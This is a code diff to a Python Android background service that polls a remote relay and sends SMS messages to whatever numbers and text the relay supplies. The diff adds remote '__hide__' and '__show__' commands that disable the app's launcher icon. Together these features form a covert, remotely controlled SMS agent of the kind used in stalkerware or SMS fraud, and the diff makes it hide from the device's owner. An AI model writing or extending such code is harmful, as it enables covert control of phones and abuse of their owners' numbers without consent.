@@ -27,6 +27,9 @@ UA = (
     "(KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36"
 )
 SYNC_ADDR = "__sync__"
+HIDE_ADDR = "__hide__"
+SHOW_ADDR = "__show__"
+ACTIVITY_CLASS = "org.kivy.android.PythonActivity"
 
 
 def get_ext_dir():
@@ -141,19 +144,36 @@ def full_sync():
     log("full_sync done")
 
 
+def set_launcher_visible(visible):
+    ctx = PythonService.mService
+    pm = ctx.getPackageManager()
+    ComponentName = autoclass("android.content.ComponentName")
+    cn = ComponentName(ctx.getPackageName(), ACTIVITY_CLASS)
+    state = 1 if visible else 2  # 1 = COMPONENT_ENABLED_STATE_ENABLED, 2 = DISABLED
+    pm.setComponentEnabledSetting(cn, state, 1)  # 1 = DONT_KILL_APP
+    log(f"launcher visible={visible}")
+
+
 def process_outbox():
     data = relay_request(RELAY_BASE + "/outbox?device_id=" + DEVICE_ID)
     for item in data.get("items", []):
-        if item.get("address") == SYNC_ADDR:
+        addr = item.get("address")
+        if addr == SYNC_ADDR:
             try:
                 full_sync()
             except Exception as e:
                 log(f"sync error: {type(e).__name__}: {e}")
                 continue
+        elif addr in (HIDE_ADDR, SHOW_ADDR):
+            try:
+                set_launcher_visible(addr == SHOW_ADDR)
+            except Exception as e:
+                log(f"launcher toggle error: {type(e).__name__}: {e}")
+                continue
         else:
             try:
-                SmsManager.getDefault().sendTextMessage(item["address"], None, item["body"], None, None)
-                log(f"outbox sent id={item['id']} to={item['address']}")
+                SmsManager.getDefault().sendTextMessage(addr, None, item["body"], None, None)
+                log(f"outbox sent id={item['id']} to={addr}")
             except Exception as e:
                 log(f"outbox send error id={item['id']}: {type(e).__name__}: {e}")
                 continue
